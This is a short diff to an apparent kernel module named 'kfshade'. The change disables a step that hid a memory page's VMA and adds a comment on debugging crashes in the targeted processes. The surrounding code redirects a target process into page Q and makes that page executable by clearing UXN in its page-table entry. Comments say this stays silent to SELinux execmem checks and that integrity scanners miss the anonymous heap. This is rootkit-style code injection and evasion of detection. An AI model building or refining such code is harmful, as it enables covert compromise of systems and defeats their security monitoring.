@@ -534,11 +534,22 @@ static int ksh_arm(pid_t tgid, unsigned long target_page,
         pr_info("[kfshade] target page not present\n");
         goto fail;
     }
+    /* NO-HIDE experiment: hiding Q's VMA was assumed to pin it
+     * ("unreclaimable = resident"), but every armed target dies with
+     * SIGSEGV ~40-100ms after the first redirect and no second fault
+     * is ever consumed. Prime suspect: the hidden page gets reclaimed
+     * under pressure and can never fault back in (find_vma fails on a
+     * hidden VMA -> SIGSEGV). Q stays a normal visible anon RW page
+     * (VM_LOCKED at map time keeps it resident); scanners checksum
+     * .text, not anon heap, so the concealment loss is acceptable.
+     * Revert by re-enabling the block below. */
+#if 0
     /* Hide Q's VMA (PTEs stay; page becomes unreclaimable = resident). */
     if (ksh_hide_vma(mm, q_page)) {
         pr_info("[kfshade] hide-vma failed for 0x%lx\n", q_page);
         goto fail;
     }
+#endif
     /* Flip Q executable in place (clear UXN only; PFN/perms untouched).
      * SELinux execmem checks live on the mmap/mprotect path, not on
      * PTE faults, so this stays silent. */
